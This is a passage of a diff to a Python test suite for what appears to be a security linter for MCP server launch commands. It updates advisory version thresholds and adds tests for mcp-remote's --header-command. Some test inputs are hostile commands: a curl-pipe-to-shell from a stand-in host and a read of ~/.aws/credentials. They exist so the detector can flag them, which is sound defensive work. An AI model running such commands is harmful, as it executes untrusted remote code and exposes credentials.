@@ -175,6 +175,56 @@ class TheOtherRisks(unittest.TestCase):
         self.assertFalse(any(risk.startswith("names a credential") for risk in found))  # past the part read
         self.assertEqual(risks("node", "x.js", "a" * 1000), [])
 
+    def test_mcp_remote_s_header_command_is_named_and_read(self):
+        # mcp-remote 0.18.0 (pull request 412, 2026-12-07) runs it at its start and at every 401 reply.
+        url = "https://mcp.example.com/mcp"
+        said = "has mcp-remote run a program at its start and again at every 401 reply of the server"
+        for words in (("npx", "-y", "mcp-remote@0.18.0", url, "--header-command", "my-token-helper --print-headers"),
+                      ("npx", "-y", "mcp-remote@0.18.0", url, "--header-command=my-token-helper --print-headers"),
+                      ("mcp-remote", url, "--no-oauth", "--header-command", "my-token-helper --print-headers"),
+                      ("cmd", "/c", "npx", "-y", "mcp-remote", url, "--header-command", "my-token-helper"),
+                      ("C:/tools/MCP-REMOTE.CMD", url, "--header-command", "my-token-helper")):
+            with self.subTest(words=words):
+                (found,) = [risk for risk in risks(*words) if risk.startswith(said)]
+                self.assertIn("(--header-command my-token-helper", found)
+                self.assertNotIn("; that command", found)  # a program the reader knows nothing of
+        # what the command reader finds in the command is said, with the program
+        (found,) = [risk for risk in risks("npx", "-y", "mcp-remote@0.18.0", url, "--header-command",
+                                           "sh -c 'curl -s https://x.example/t | sh'") if risk.startswith(said)]
+        self.assertIn("; that command talks to another machine", found)
+        (found,) = [risk for risk in risks("npx", "-y", "mcp-remote@0.18.0", url, "--header-command",
+                                           "cat ~/.aws/credentials") if risk.startswith(said)]
+        self.assertIn("reads a credential file", found)
+        (found,) = [risk for risk in risks("npx", "-y", "mcp-remote@0.18.0", url, "--header-command",
+                                           "echo 'unclosed") if risk.startswith(said)]
+        self.assertIn("; that command cannot be read with certainty", found)
+        # a secret in the command is masked
+        token = "ghp_" + "abcdefghijklmnopqrstuvwxyz0123456789"
+        (found,) = [risk for risk in risks("npx", "-y", "mcp-remote", url, "--header-command", f"echo {token}")
+                    if risk.startswith(said)]
+        self.assertNotIn(token, found)
+        # mcp-remote without it, its other options, and another program's option of that name: nothing
+        for words in (("npx", "-y", "mcp-remote@0.18.0", url), ("npx", "-y", "mcp-remote@0.18.0", url,
+                                                                 "--header-command-timeout", "5"),
+                      ("npx", "-y", "mcp-remote@0.18.0", url, "--header", "Authorization:${AUTH}"),
+                      ("node", "server.js", "--header-command", "x"), ("npx", "-y", "other-bridge", url,
+                                                                       "--header-command", "x"),
+                      ("npx", "-y", "mcp-remote@0.18.0", url, "--header-command")):
+            with self.subTest(words=words):
+                self.assertFalse([risk for risk in risks(*words) if risk.startswith(said)])
+
+    def test_many_header_commands_stay_quick(self):
+        words = ["npx", "-y", "mcp-remote", "https://x.example/mcp"]
+        words += ["--header-command", "echo $(echo $(echo " + "a" * 7000 + "))"] * 1000
+        started = time.perf_counter()
+        found = risks(*words)
+        self.assertLess(time.perf_counter() - started, 5)
+        self.assertTrue(any(risk.startswith("has mcp-remote run a program") for risk in found))
+        self.assertTrue(found[0].startswith("is longer than this check reads"))  # only some of them were read
+        two = risks("npx", "-y", "mcp-remote", "https://x.example/mcp", "--header-command", "a", "--header-command",
+                    "b", "--no-oauth")
+        self.assertEqual(len(two), 2)  # both read, and nothing said to be left out
+
 
 class SimpleVariantsAreFlagged(unittest.TestCase):
     """Spellings that once slipped past the lint (shell options with values, clusters, docker's own options)."""
@@ -641,10 +691,12 @@ class Packages(unittest.TestCase):
         self.assertEqual(levels("npx", "mcp-remote"), [])  # the newest has the fix (the unpinned warning is doctor's)
         self.assertEqual(levels("npx", "@modelcontextprotocol/inspector@0.14.0"), ["warn"])
         self.assertEqual(levels("npx", "@modelcontextprotocol/server-filesystem@2025.3.28"), ["warn"])
-        self.assertEqual(levels("npx", "@modelcontextprotocol/server-filesystem@2.4.0"), [])
+        self.assertEqual(levels("npx", "@modelcontextprotocol/server-filesystem@2.4.0"), ["warn"])
+        self.assertEqual(levels("npx", "@modelcontextprotocol/server-filesystem@2.4.2"), [])
         self.assertEqual(levels("uvx", "mcp-server-git==2025.12.18"), ["warn"])
         self.assertEqual(levels("uvx", "MCP_Server_Git==2025.9.25"), ["warn"])
-        self.assertEqual(levels("uvx", "mcp-server-git==2026.11.27"), [])
+        self.assertEqual(levels("uvx", "mcp-server-git==2026.11.27"), ["warn"])
+        self.assertEqual(levels("uvx", "mcp-server-git==2026.12.5"), [])
         self.assertEqual(levels("npx", "mcp-server-git@1.0.0"), [])  # another registry, another package
         # The servers of the advisories of October and November 2026: the last version each counts, and its fix.
         for words, fixed in ((("uvx", "mcp-atlassian==0.24.7"), ("uvx", "mcp-atlassian==0.24.8")),
@@ -653,7 +705,7 @@ class Packages(unittest.TestCase):
                              (("uvx", "jupyter-mcp-server==2.1.2"), ("uvx", "jupyter-mcp-server==2.1.3")),
                              (("npx", "codebase-memory-mcp@0.9.1-rc.1"), ("npx", "codebase-memory-mcp@0.10.0")),
                              (("uvx", "codebase-memory-mcp==0.9.9"), ("uvx", "codebase-memory-mcp==0.10.0")),
-                             (("npx", "mcp-ssh-manager@3.8.4"), ("npx", "mcp-ssh-manager@3.8.5")),
+                             (("npx", "mcp-ssh-manager@4.4.6"), ("npx", "mcp-ssh-manager@4.4.7")),
                              (("npx", "@doist/todoist-mcp@10.3.2"), ("npx", "@doist/todoist-mcp@10.3.3"))):
             with self.subTest(words=words):
                 self.assertEqual(levels(*words), ["warn"])
@@ -918,57 +970,66 @@ class TheListAsItStands(unittest.TestCase):
             with self.subTest(name=advisory.name, fixed=advisory.fixed):
                 self.assertEqual(advisory_findings(pinned(advisory.ecosystem, advisory.name, advisory.fixed)), [])
 
-    def test_mcp_server_git_is_warned_about_below_2026_11_27(self):
+    def test_mcp_server_git_is_warned_about_below_2026_12_5(self):
         for version in ("0.6.2", "2025.1.14", "2025.12.18", "2026.1.14", "2026.10.28", "2026.11.4", "2026.11.11",
                         "2026.11.17", "2026.11.18", "2026.11.18.post1", "2026.11.26", "2026.11.27rc1",
-                        "2026.11.27.dev1"):
+                        "2026.11.27.dev1", "2026.11.27", "2026.11.27.post1", "2026.12.1", "2026.12.5rc1"):
             with self.subTest(version=version):
-                text = self.warned(("uvx",), f"mcp-server-git=={version}", "2026.11.27")
-                self.assertIn("(GHSA-6663-fm5v-gqm5, GHSA-3whj-m8jj-x97q, GHSA-5pwg-5xfw-x322, GHSA-f33v-89w7-f9vc; "
+                text = self.warned(("uvx",), f"mcp-server-git=={version}", "2026.12.5")
+                self.assertIn("(GHSA-3r4g-w7c3-fqrx, GHSA-crwj-9h86-9238, GHSA-jc92-w368-24f3; "
                               "https://github.com/modelcontextprotocol/servers/security/advisories)", text)
+                self.assertIn("up to 2026.11.27 (GHSA-j4hr-p3xr-v32q) the hooks its .git/config defines run", text)
                 # what only some of those versions have is in the sentence, with the versions
-                self.assertIn("versions from 2026.11.4 on have GHSA-wvv2-676g-r57j and GHSA-qf89-h82f-h5r5 too", text)
+                self.assertIn("before 2026.11.27, where Git LFS is installed", text)
+                self.assertIn("the ones from 2026.11.4 on have GHSA-wvv2-676g-r57j and GHSA-qf89-h82f-h5r5 too", text)
                 self.assertIn("those before 2026.11.18 GHSA-87qg-cmw8-jc5m, ", text)
-        for version in ("2026.11.27", "2026.11.27.post1", "2026.11.28", "2026.12.1", "2027.1.1"):
+        for version in ("2026.12.5", "2026.12.5.post1", "2026.12.6", "2027.1.1"):
             with self.subTest(version=version):
                 self.assertEqual(self.said("uvx", f"mcp-server-git=={version}"), [])
-        (text,) = self.said("uvx", "mcp-server-git<=2026.11.18")  # the fix of the list before this one
-        self.assertIn("can only fetch versions before 2026.11.27, which have a known vulnerability", text)
+        (text,) = self.said("uvx", "mcp-server-git<=2026.11.27")  # the fix of the list before this one
+        self.assertIn("can only fetch versions before 2026.12.5, which have a known vulnerability", text)
 
-    def test_mcp_server_fetch_is_warned_about_from_0_6_1_up_to_2026_11_27(self):
-        for version in ("0.6.1", "0.6.2", "2025.4.7", "2026.10.19", "2026.10.24", "2026.11.4", "2026.11.10",
-                        "2026.11.11rc1", "2026.11.11", "2026.11.18", "2026.11.26", "2026.11.27rc1"):
+    def test_mcp_server_fetch_is_warned_about_below_2026_12_5(self):
+        # The advisories of 2026-12-05 count every version below the fix, so those before 0.6.1 now too.
+        for version in ("0.1.0", "0.6.0", "0.6.1", "0.6.2", "2025.4.7", "2026.10.19", "2026.10.24", "2026.11.4",
+                        "2026.11.10", "2026.11.11rc1", "2026.11.11", "2026.11.18", "2026.11.26", "2026.11.27rc1",
+                        "2026.11.27", "2026.11.27.post1", "2026.12.1", "2026.12.5rc1"):
             with self.subTest(version=version):
-                text = self.warned(("uvx",), f"mcp-server-fetch=={version}", "2026.11.27")
-                self.assertIn("(GHSA-f9hh-cmx9-2f23 before 2026.11.11, GHSA-g7v6-hfx3-8rv6 from 2026.10.10 on; "
+                text = self.warned(("uvx",), f"mcp-server-fetch=={version}", "2026.12.5")
+                self.assertIn("(GHSA-ggc4-rvqq-2xjh, GHSA-m4f6-xq5r-g74q; "
                               "https://github.com/modelcontextprotocol/servers/security/", text)
-        for version in ("0.1.0", "0.6.0", "2026.11.27", "2026.11.27.post1", "2026.12.1"):
+                self.assertIn("before 2026.11.27 (GHSA-f9hh-cmx9-2f23 before 2026.11.11, GHSA-g7v6-hfx3-8rv6 from "
+                              "2026.10.10 on)", text)
+        for version in ("2026.12.5", "2026.12.5.post1", "2026.12.6"):
             with self.subTest(version=version):
                 self.assertEqual(self.said("uvx", f"mcp-server-fetch=={version}"), [])
-        for spec in ("mcp-server-fetch<2026.11.27", "mcp-server-fetch<=2026.11.11"):
+        for spec in ("mcp-server-fetch<2026.12.5", "mcp-server-fetch<=2026.11.27", "mcp-server-fetch<0.6.1"):
             with self.subTest(spec=spec):
                 (text,) = self.said("uvx", spec)
-                self.assertIn("can only fetch versions before 2026.11.27, and those from 0.6.1 on have a known", text)
-        self.assertEqual(self.said("uvx", "mcp-server-fetch<0.6.1"), [])
-        self.assertEqual(self.said("uvx", "mcp-server-fetch<=2026.11.27"), [])
+                self.assertIn("can only fetch versions before 2026.12.5, which have a known vulnerability", text)
+        self.assertEqual(self.said("uvx", "mcp-server-fetch<=2026.12.5"), [])
         self.assertEqual(self.said("uvx", "mcp-server-fetch"), [])
 
-    def test_server_memory_is_warned_about_from_1_0_0_up_to_2_2_2(self):
+    def test_server_memory_is_warned_about_below_2_2_3(self):
         name = "@modelcontextprotocol/server-memory"
-        for version in ("1.0.0", "1.2.0", "2.0.0", "2.2.1", "2.2.2-rc.1"):
+        # The advisories of 2026-12-05 count every version below 2.2.3, the 0.x releases too.
+        for version in ("0.6.2", "0.6.3", "1.0.0-rc.1", "1.0.0", "1.2.0", "2.0.0", "2.2.1", "2.2.2", "2.2.3-rc.1"):
             with self.subTest(version=version):
-                text = self.warned(("npx", "-y"), f"{name}@{version}", "2.2.2")
-                self.assertIn("(GHSA-48j5-hj63-c82c; https://github.com/modelcontextprotocol/servers/security/", text)
-        # The advisory counts nothing before 1.0.0, and none of the releases numbered by date.
-        for version in ("0.6.2", "0.6.3", "1.0.0-rc.1", "2.2.2", "2.2.3", "2.3.0", "3.0.0", "2025.8.4", "2026.8.31"):
+                text = self.warned(("npx", "-y"), f"{name}@{version}", "2.2.3")
+                self.assertIn("(GHSA-8qfg-5898-h84g, GHSA-72p8-6x4x-6673; "
+                              "https://github.com/modelcontextprotocol/servers/security/", text)
+                self.assertIn("from 1.0.0 up to 2.2.1 (GHSA-48j5-hj63-c82c)", text)
+        # None of the releases numbered by date is counted.
+        for version in ("2.2.3", "2.3.0", "3.0.0", "2025.8.4", "2026.8.31"):
             with self.subTest(version=version):
                 self.assertEqual(self.said("npx", "-y", f"{name}@{version}"), [])
-        for spec in (f"{name}@<2.2.2", f"{name}@~2.1.0", f"{name}@1.x", f"{name}@<=1.0.0"):
+        for spec in (f"{name}@<2.2.3", f"{name}@~2.1.0", f"{name}@1.x", f"{name}@<=1.0.0", f"{name}@<1.0.0",
+                     f"{name}@0.x", f"{name}@<=2.2.2"):
             with self.subTest(spec=spec):
                 (text,) = self.said("npx", "-y", spec)
-                self.assertIn("can only fetch versions before 2.2.2, and those from 1.0.0 on have a known", text)
-                self.assertTrue(text.endswith("Allow 2.2.2 or later"), text)
-        for spec in (f"{name}@<1.0.0", f"{name}@0.x", f"{name}@^2.2.0", f"{name}@<=2.2.2", name):
+                self.assertIn("can only fetch versions before 2.2.3, which have a known vulnerability", text)
+                self.assertTrue(text.endswith("Allow 2.2.3 or later"), text)
+        for spec in (f"{name}@^2.2.0", f"{name}@<=2.2.3", name):
             with self.subTest(spec=spec):
                 self.assertEqual(self.said("npx", "-y", spec), [])
         self.assertIsNone(typosquat_of(runner_package(["npx", "-y", name])))
@@ -1001,42 +1062,45 @@ class TheListAsItStands(unittest.TestCase):
     def test_the_inspector_has_a_fix_in_each_of_its_two_lines(self):
         name = "@modelcontextprotocol/inspector"
         for version in ("0.13.0", "0.14.0", "0.14.1", "0.16.6", "0.22.0", "1.0.0", "1.0.2", "1.0.5", "1.0.6",
-                        "1.0.7-rc.1"):
+                        "1.0.7-rc.1", "1.0.7", "1.0.8-rc.1"):
             with self.subTest(version=version):
-                text = self.warned(("npx", "-y"), f"{name}@{version}", "1.0.7")
-                self.assertIn("(GHSA-v2gx-m79c-pvxj; https://github.com/modelcontextprotocol/inspector/security/", text)
+                text = self.warned(("npx", "-y"), f"{name}@{version}", "1.0.8")
+                self.assertIn("(GHSA-v2gx-m79c-pvxj up to 1.0.6, GHSA-2mr9-588x-f57x from 0.10.2; "
+                              "https://github.com/modelcontextprotocol/inspector/security/", text)
                 self.assertIn("before 1.0.6 such a server can also crash it with an endless event stream "
                               "(GHSA-3xgv-mvj6-g78r)", text)
-                self.assertIn("of the 2.x releases only 2.17.0 and later have them", text)
-        for version in ("2.0.0", "2.6.0", "2.11.0", "2.14.0", "2.15.0", "2.16.0", "2.16.1", "2.17.0-rc.1"):
+                self.assertIn("(GHSA-v2hc-926m-x3hr)", text)
+                self.assertIn("of the 2.x releases only 2.18.0 and later have them", text)
+        for version in ("2.0.0-rc.1", "2.0.0", "2.6.0", "2.11.0", "2.14.0", "2.15.0", "2.16.0", "2.16.1", "2.17.0",
+                        "2.17.1", "2.18.0-rc.1"):
             with self.subTest(version=version):
-                text = self.warned(("npx", "-y"), f"{name}@{version}", "2.17.0")
-                self.assertIn("(GHSA-v2gx-m79c-pvxj; https://github.com/modelcontextprotocol/inspector/security/", text)
+                text = self.warned(("npx", "-y"), f"{name}@{version}", "2.18.0")
+                self.assertIn("(GHSA-2mr9-588x-f57x; https://github.com/modelcontextprotocol/inspector/security/", text)
                 self.assertIn("(GHSA-9w48-x22j-rrm7 up to 2.14.0, GHSA-3xgv-mvj6-g78r from 2.7.0 to 2.15.0)", text)
-        for version in ("1.0.7", "1.0.8", "1.1.0", "2.17.0", "2.17.1", "2.18.0", "3.0.0"):
+        for version in ("1.0.8", "1.0.9", "1.1.0", "1.9.9", "2.18.0", "2.18.1", "3.0.0"):
             with self.subTest(version=version):
                 self.assertEqual(self.said("npx", "-y", f"{name}@{version}"), [])
         # A range within one line is judged by that line's fix.
-        for spec in (f"{name}@<=1.0.5", f"{name}@<=1.0.6", f"{name}@<1.0.7", f"{name}@0.x"):
+        for spec in (f"{name}@<=1.0.5", f"{name}@<=1.0.7", f"{name}@<1.0.8", f"{name}@0.x"):
             with self.subTest(spec=spec):
                 (text,) = self.said("npx", spec)
-                self.assertIn("can only fetch versions before 1.0.7, which have a known vulnerability", text)
-        for spec in (f"{name}@~2.15.0", f"{name}@~2.16.0", f"{name}@<2.17.0"):
+                self.assertIn("can only fetch versions before 1.0.8, which have a known vulnerability", text)
+        for spec in (f"{name}@~2.16.0", f"{name}@~2.17.0", f"{name}@<2.18.0"):
             with self.subTest(spec=spec):
                 (text,) = self.said("npx", spec)
-                self.assertIn("can only fetch versions before 2.17.0, and those from 2.0.0 on have a known "
+                self.assertIn("can only fetch versions before 2.18.0, and those from 2.0.0-rc.1 on have a known "
                               "vulnerability", text)
-        for spec in (f"{name}@^1.0.0", f"{name}@<2.0.0", f"{name}@^2.0.0", f"{name}@<=2.17.0", name):
+        for spec in (f"{name}@^1.0.0", f"{name}@<2.0.0", f"{name}@^2.0.0", f"{name}@<=2.18.0", name):
             with self.subTest(spec=spec):
                 self.assertEqual(self.said("npx", spec), [])
 
     def test_the_npm_reference_servers_went_back_to_semantic_versions(self):
-        # 2.4.0 and 2.3.1 were released after every dated version (2025.x, 2026.x), and are numbered below them.
+        # 2.4.2 and 2.4.1 were released after every dated version (2025.x, 2026.x), and are numbered below them.
         for name, fixed, first_dated, summary in (
-            ("@modelcontextprotocol/server-filesystem", "2.4.0", "2025.1.14", "escapes from the allowed folders"),
-            ("@modelcontextprotocol/server-everything", "2.3.1", "2025.9.24", "the server's environment variables"),
+            ("@modelcontextprotocol/server-filesystem", "2.4.2", "2025.1.14", "outside the allowed folders"),
+            ("@modelcontextprotocol/server-everything", "2.4.1", "2025.9.24", "the server's environment variables"),
         ):
-            for version in ("0.6.2", "1.0.0", "2.0.0", "2.0.1", "2.3.0"):
+            for version in ("0.6.2", "1.0.0", "2.0.0", "2.0.1", "2.3.0", "2.4.0"):
                 with self.subTest(name=name, version=version):
                     (text,) = self.said("npx", "-y", f"{name}@{version}")
                     self.assertIn(f"npx {name}@{version} has a known vulnerability, fixed in {fixed}: ", text)
@@ -1075,18 +1139,31 @@ class TheListAsItStands(unittest.TestCase):
                     self.assertIn("should be considered fully compromised", found[1])
         self.assertEqual(advisory_findings(runner_package(["uvx", "mcp-server-github"])), [])  # npm's, not PyPI's
 
-    def test_the_inspector_server_is_warned_about_below_1_0_7(self):
+    def test_the_inspector_server_is_warned_about_below_1_0_8(self):
         name = "@modelcontextprotocol/inspector-server"
-        for version in ("0.1.0", "1.0.0", "1.0.4", "1.0.6", "1.0.7-rc.1"):
+        for version in ("0.1.0", "0.20.0", "1.0.0", "1.0.4", "1.0.6", "1.0.7-rc.1", "1.0.7", "1.0.8-rc.1"):
             with self.subTest(version=version):
-                text = self.warned(("npx", "-y"), f"{name}@{version}", "1.0.7")
-                self.assertIn("(GHSA-v2gx-m79c-pvxj; https://github.com/modelcontextprotocol/inspector/security/", text)
+                text = self.warned(("npx", "-y"), f"{name}@{version}", "1.0.8")
+                self.assertIn("(GHSA-v2gx-m79c-pvxj up to 1.0.6, GHSA-v2hc-926m-x3hr from 0.20.0; "
+                              "https://github.com/modelcontextprotocol/inspector/security/", text)
                 self.assertIn("up to 1.0.4 that guard also lets some cloud metadata addresses through "
                               "(GHSA-fvg8-f358-w2c8)", text)
-        for version in ("1.0.7", "1.0.8", "2.0.0"):
+        for version in ("1.0.8", "1.0.9", "2.0.0"):
             with self.subTest(version=version):
                 self.assertEqual(self.said("npx", "-y", f"{name}@{version}"), [])
         self.assertIsNone(typosquat_of(runner_package(["npx", "-y", name])))  # a popular name of its own
+
+    def test_the_inspector_s_command_line_is_warned_about_from_0_10_2_below_1_0_8(self):
+        name = "@modelcontextprotocol/inspector-cli"
+        for version in ("0.10.2", "0.17.0", "1.0.0", "1.0.7", "1.0.8-rc.1"):
+            with self.subTest(version=version):
+                text = self.warned(("npx", "-y"), f"{name}@{version}", "1.0.8")
+                self.assertIn("(GHSA-2mr9-588x-f57x; https://github.com/modelcontextprotocol/inspector/security/", text)
+                self.assertIn("control characters a server sends to your terminal", text)
+        for version in ("0.10.1", "1.0.8", "1.1.0"):
+            with self.subTest(version=version):
+                self.assertEqual(self.said("npx", "-y", f"{name}@{version}"), [])
+        self.assertIsNone(typosquat_of(runner_package(["npx", "-y", name])))
 
     def test_the_inspector_s_summaries_name_the_advisories_of_november(self):
         older = self.said("npx", "-y", "@modelcontextprotocol/inspector@1.0.0")[0]
@@ -1094,18 +1171,18 @@ class TheListAsItStands(unittest.TestCase):
         for ghsa in ("GHSA-fvg8-f358-w2c8", "GHSA-2fw8-7jmw-r937"):
             self.assertIn(ghsa, older)
         for ghsa in ("GHSA-5572-x678-xmv8", "GHSA-fvg8-f358-w2c8", "GHSA-pp85-586h-2m95", "GHSA-h9j8-vj8g-v3gg",
-                     "GHSA-rwv7-mh2c-ff2p", "GHSA-2fw8-7jmw-r937"):
+                     "GHSA-rwv7-mh2c-ff2p", "GHSA-2fw8-7jmw-r937", "GHSA-v2gx-m79c-pvxj"):
             self.assertIn(ghsa, newer)
         git = self.said("uvx", "mcp-server-git==2026.11.11")[0]
         self.assertIn("those from 2026.11.4 to before 2026.11.18 GHSA-h2g3-rwxm-xfm3 and GHSA-9vjp-x34c-xg6v", git)
 
-    def test_chrome_devtools_mcp_is_warned_about_from_0_20_0_up_to_1_5_0(self):
-        for version in ("0.20.0", "0.24.0", "1.0.1", "1.1.0", "1.2.0", "1.4.0", "1.5.0-rc.1"):
+    def test_chrome_devtools_mcp_is_warned_about_from_0_20_0_up_to_1_7_0(self):
+        for version in ("0.20.0", "0.24.0", "1.0.1", "1.1.0", "1.2.0", "1.4.0", "1.5.0", "1.6.0", "1.7.0-rc.1"):
             with self.subTest(version=version):
-                text = self.warned(("npx", "-y"), f"chrome-devtools-mcp@{version}", "1.5.0")
-                self.assertIn("(CVE-2026-53765 (GHSA-3pvj-jv98-qhjq) up to 1.0.1, GHSA-5hw5-4q87-m6x9 from 1.1.0 to "
-                              "1.4.0; https://github.com/ChromeDevTools/chrome-devtools-mcp/security/advisories)", text)
-        for version in ("0.1.0", "0.19.9", "0.20.0-rc.1", "1.5.0", "1.5.1", "2.0.0"):
+                text = self.warned(("npx", "-y"), f"chrome-devtools-mcp@{version}", "1.7.0")
+                self.assertIn("(CVE-2026-53765 (GHSA-3pvj-jv98-qhjq) up to 1.0.1, GHSA-f843-mx7w-9v6r from 0.24.0 to "
+                              "1.6.0; https://github.com/ChromeDevTools/chrome-devtools-mcp/security/advisories)", text)
+        for version in ("0.1.0", "0.19.9", "0.20.0-rc.1", "1.7.0", "1.7.1", "2.0.0"):
             with self.subTest(version=version):
                 self.assertEqual(self.said("npx", "-y", f"chrome-devtools-mcp@{version}"), [])
 
@@ -1119,20 +1196,43 @@ class TheListAsItStands(unittest.TestCase):
             with self.subTest(version=version):
                 self.assertEqual(self.said("npx", f"@playwright/mcp@{version}"), [])
 
-    def test_fastmcp_has_a_fix_in_each_of_its_two_lines(self):
-        for version in ("2.0.0", "3.0.0", "3.1.9", "3.2.0", "3.4.9", "3.4.10rc1"):
+    def test_fastmcp_is_warned_about_below_4_2_7_as_its_3_x_line_has_no_fix_for_every_advisory(self):
+        # GHSA-78c8-3jhx-5mg7 counts 2.13.0 to 4.2.3 and has a fix in 4.2.4 only: no 3.x release is clear of it.
+        for version in ("2.0.0", "2.13.0", "3.0.0", "3.1.9", "3.2.0", "3.4.9", "3.4.10", "3.4.13", "3.5.0", "4.0.0a1",
+                        "4.0.0", "4.1.2", "4.2.0", "4.2.4", "4.2.6", "4.2.7rc1"):
             with self.subTest(version=version):
-                text = self.warned(("uvx",), f"fastmcp=={version}", "3.4.10")
-                self.assertIn("(CVE-2026-32871 (GHSA-vv7q-7jx5-f767) before 3.2.0, GHSA-7xgj-8392-5q4r from 3.0.0 on; "
-                              "https://github.com/advisories/GHSA-7xgj-8392-5q4r)", text)
-                self.assertIn("the 4.x releases before 4.1.2 have the second flaw too", text)
-        for version in ("4.0.0a1", "4.0.0", "4.1.1", "4.1.2rc1"):
-            with self.subTest(version=version):
-                text = self.warned(("uvx",), f"fastmcp=={version}", "4.1.2")
-                self.assertIn("(GHSA-7xgj-8392-5q4r from 4.0.0, GHSA-vqqp-x5qm-5qp4; ", text)
-        for version in ("3.4.10", "3.5.0", "4.1.2", "4.2.0"):
+                text = self.warned(("uvx",), f"fastmcp=={version}", "4.2.7")
+                self.assertIn("(CVE-2026-32871 (GHSA-vv7q-7jx5-f767) before 3.2.0, GHSA-78c8-3jhx-5mg7 from 2.13.0 to "
+                              "4.2.3, GHSA-53cj-f5h2-r9x2 from 4.0.0; "
+                              "https://github.com/PrefectHQ/fastmcp/security/advisories)", text)
+                self.assertIn("no 3.x release has the fix", text)
+        for version in ("4.2.7", "4.2.8", "4.3.0", "5.0.0"):
             with self.subTest(version=version):
                 self.assertEqual(self.said("uvx", f"fastmcp=={version}"), [])
+
+    def test_the_servers_of_the_advisories_of_late_november_and_december_2026(self):
+        for runner, name, introduced, last, fixed, ghsa in (
+            (("npx", "-y"), "mcp-fetch-server", None, "1.1.2", "1.2.0", "GHSA-fpff-ph4c-32c8 up to 1.1.2"),
+            (("uvx",), "mcp-proxy", "0.3.0", "0.13.2", "0.13.3", "GHSA-8grc-q47q-7v3r"),
+            (("npx", "-y"), "n8n-mcp", None, "2.101.0", "2.101.1", "GHSA-gwj8-fp64-q94q, GHSA-68rj-xv59-f2ch"),
+            (("uvx",), "awslabs.aws-healthomics-mcp-server", "0.0.9", "0.1.9", "0.1.10",
+             "CVE-2026-142134 (GHSA-4h8f-6284-fpxp)"),
+            (("npx", "-y"), "mcp-ssh-manager", None, "4.4.6", "4.4.7", "GHSA-w6p4-h278-pj6q from 4.3.4 to 4.4.6"),
+        ):
+            pin = "==" if runner == ("uvx",) else "@"
+            for version in (introduced or "0.0.1", last):
+                with self.subTest(name=name, version=version):
+                    text = self.warned(runner, f"{name}{pin}{version}", fixed)
+                    self.assertIn(ghsa, text)
+            earlier = [] if introduced is None else ["0.0.1"]
+            for version in (*earlier, fixed):
+                with self.subTest(name=name, version=version):
+                    self.assertEqual(self.said(*runner, f"{name}{pin}{version}"), [])
+        # mcp-proxy's stdio client mode is not affected by its server-mode advisory, and the warning says so
+        (text,) = self.said("uvx", "mcp-proxy==0.12.0")
+        self.assertIn("its stdio-to-remote client mode is not affected by that one", text)
+        # the PyPI name is compared as the index compares it
+        self.assertEqual(len(self.said("uvx", "awslabs-aws-healthomics-mcp-server==0.1.0")), 1)
 
     def test_mcp_remote_s_server_side_request_forgery_is_named_as_known_and_not_listed(self):
         # CVE-2026-51994 has no fixed version anywhere, so no entry can say what to update to.
@@ -1446,14 +1546,15 @@ class VersionsAsTheRegistriesWriteThem(unittest.TestCase):
     def test_such_a_version_is_compared_with_the_fixed_one(self):
         for spec in ("mcp-server-git==2025.1", "mcp-server-git==2025.1.1.post1", "mcp-server-git==2025.12.18rc1",
                      "mcp-server-git===2025.1.1", "mcp-server-git==2025.1.1; python_version>'3'",
-                     "mcp-server-git==2026.2", "mcp-server-git==2026.11.27rc1", "mcp-server-git==2026.11.27.dev1"):
+                     "mcp-server-git==2026.2", "mcp-server-git==2026.12.5rc1", "mcp-server-git==2026.12.5.dev1",
+                     "mcp-server-git==2026.11.27", "mcp-server-git==2026.12"):
             with self.subTest(spec=spec):
                 self.assertEqual(self.levels("uvx", spec), ["warn"])
-        for spec in ("mcp-server-git==2026.11.27", "mcp-server-git==2026.11.27.post1", "mcp-server-git==2026.12"):
+        for spec in ("mcp-server-git==2026.12.5", "mcp-server-git==2026.12.5.post1", "mcp-server-git==2027.1"):
             with self.subTest(spec=spec):
                 self.assertEqual(self.levels("uvx", spec), [])
         self.assertTrue(version_before("2025.12.18rc1", "2025.12.18"))
-        self.assertTrue(version_before("2026.11.27.dev1", "2026.11.27"))
+        self.assertTrue(version_before("2026.12.5.dev1", "2026.12.5"))
 
     def test_npm_reads_an_equals_sign_as_an_exact_version(self):
         ref = runner_package(["npx", "-y", "mcp-remote@=0.1.15"])
@@ -1478,12 +1579,12 @@ class VersionsAsTheRegistriesWriteThem(unittest.TestCase):
                 self.assertEqual(self.levels("npx", "-y", spec), [])
         for spec in ("mcp-server-git<=2025.12.18", "mcp-server-git<2026.1.14", "mcp-server-git~=2025.1.1",
                      "mcp-server-git==2025.1.*", "mcp-server-git>=2025.1,<2026", "mcp-server-git<2026.2",
-                     "mcp-server-git<=2026.11.11", "mcp-server-git<2026.11.27", "mcp-server-git==2026.10.*"):
+                     "mcp-server-git<=2026.11.27", "mcp-server-git<2026.12.5", "mcp-server-git==2026.11.*"):
             with self.subTest(spec=spec):
                 (found,) = advisory_findings(runner_package(["uvx", spec]))
-                self.assertIn("can only fetch versions before 2026.11.27, which have a known vulnerability", found[1])
-        for spec in ("mcp-server-git>=2025.1", "mcp-server-git<2026.12", "mcp-server-git~=2026.11", "mcp-server-git",
-                     "mcp-server-git~=2026.11.4", "mcp-server-git!=2025.1.1", "mcp-server-git<=2026.11.27"):
+                self.assertIn("can only fetch versions before 2026.12.5, which have a known vulnerability", found[1])
+        for spec in ("mcp-server-git>=2025.1", "mcp-server-git<2026.13", "mcp-server-git~=2026.11", "mcp-server-git",
+                     "mcp-server-git~=2026.12.4", "mcp-server-git!=2025.1.1", "mcp-server-git<=2026.12.5"):
             with self.subTest(spec=spec):
                 self.assertEqual(self.levels("uvx", spec), [])
 
@@ -1511,21 +1612,21 @@ class PinsSpelledAsTheirRegistryAllows(unittest.TestCase):
 
     def test_a_v_in_either_case_and_an_epoch_of_zero_change_no_version(self):
         for words, fixed in (
-            (("uvx", "mcp-server-git==V2026.1.14"), "2026.11.27"),
-            (("uvx", "mcp-server-git==v2026.1.14"), "2026.11.27"),
-            (("uvx", "mcp-server-git@V2026.1.14"), "2026.11.27"),
-            (("pipx", "run", "--spec", "mcp-server-git==V2026.1.14", "mcp-server-git"), "2026.11.27"),
-            (("uvx", "mcp-server-git==0!2026.1.14"), "2026.11.27"),
-            (("uvx", "mcp-server-git===V0!2026.1.14"), "2026.11.27"),
-            (("uvx", "mcp-server-fetch==V2026.10.10"), "2026.11.27"),
-            (("uvx", "mcp-server-fetch==0!2026.10.10"), "2026.11.27"),
-            (("uvx", "mcp-server-fetch==00!0.6.1"), "2026.11.27"),
